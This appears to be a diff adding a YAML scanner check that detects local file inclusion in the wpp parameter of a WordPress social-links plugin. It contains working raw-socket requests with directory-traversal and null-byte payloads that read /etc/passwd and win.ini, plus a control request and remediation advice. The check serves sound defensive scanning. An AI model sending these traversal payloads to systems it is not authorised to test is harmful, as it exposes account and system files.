@@ -1,0 +1,113 @@
+# WordPress Floating Social Media Links plugin <= 1.4.2 — local file inclusion in fsml-hideshow.js.php (wpp parameter)
+#
+# fsml-hideshow.js.php of the Floating Social Media Links plugin includes the file named by the wpp parameter without
+# checking it, so a traversal path (ended with a null byte on old PHP) returns any local file the web server can read.
+# No NVD CVE.
+#
+# Detection (QoD 75): GET <dir>/wp-content/plugins/floating-social-media-links/fsml-hideshow.js.php?wpp=<15 x ../>
+# etc/passwd%00 (and windows/win.ini as a second location) must return a root account line root:<x>:0:0: (or the
+# [fonts] section of win.ini). A control request for a random absent file must NOT return either, which rules out
+# endpoints that print a system file whatever they are given. The path is sent verbatim over a raw socket because
+# HTTP clients normalise ../ away. The verdict is computed in a script so the account line (it can hold a password
+# hash) is never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_wordpress_floating_social_media_wpp_rfi_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control and an exact account-line pattern.
+uid: 148a0404-353e-4bfe-836a-84d5ee9fb044
+name: "WordPress Floating Social Media Links plugin wpp parameter local file inclusion"
+description: |
+  Detects the local file inclusion in the wpp parameter of fsml-hideshow.js.php in the WordPress Floating Social
+  Media Links plugin 1.4.2 and earlier.
+
+  The test sends a traversal path to /etc/passwd (and to windows/win.ini as a second location) in the wpp
+  parameter, verbatim over a raw socket, and reports the finding when the reply holds a root account line (or the
+  [fonts] section of win.ini). A control request for a random absent file must not return either, which rules
+  out endpoints that print a system file whatever they are given. Only system files are read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, floating-social-media-links, php, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: q
+
+  - id: init-p1
+    action: set_var
+    var_name: p1
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/wordpress", "/wp", "/blog"]
+      var: adir
+
+  - id: init-p2
+    action: set_var
+    var_name: p2
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: p1
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}/wp-content/plugins/floating-social-media-links/fsml-hideshow.js.php?wpp=../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p1
+
+  - id: p2
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}/wp-content/plugins/floating-social-media-links/fsml-hideshow.js.php?wpp=../../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: 'p1.connected'
+    timeout_secs: 10
+    store_as: p2
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}/wp-content/plugins/floating-social-media-links/fsml-hideshow.js.php?wpp=../../../../../../../../../../../../../../../etc/{{q.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: 'p1.connected'
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the account line (it can hold a password hash) is never copied into the finding.
+  - id: check
+    action: script
+    store_as: res
+    condition: 'p1.connected && ctl.connected && type_of(ctl.banner) == "string"'
+    code: |
+      let a = if type_of(p1.banner) == "string" { p1.banner } else { "" };
+      let b = if type_of(p2.banner) == "string" { p2.banner } else { "" };
+      let hit = ereg("root:[^:\\r\\n]*:0:0:", a) || ereg("\\[fonts\\]", b);
+      let c = ereg("root:[^:\\r\\n]*:0:0:", ctl.banner) || ereg("\\[fonts\\]", ctl.banner);
+      #{ ok: hit && !c }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "WordPress Floating Social Media Links plugin wpp parameter local file inclusion"
+        description: "A traversal path in the wpp parameter of fsml-hideshow.js.php returned the content of a system file (a root account line of /etc/passwd or the [fonts] section of win.ini), while a random absent file returned none: the plugin includes the named file without checking it, so any local file the web server can read can be included, and PHP files in it are executed."
+        remediation: "Remove the Floating Social Media Links plugin or upgrade it to a release newer than 1.4.2; block direct access to its fsml-hideshow.js.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{adir}}/wp-content/plugins/floating-social-media-links/fsml-hideshow.js.php?wpp=../../../../../../../../../../../../../../../etc/passwd%00 on port {{port}} returned a system file; a random absent file did not"
+      stop: true
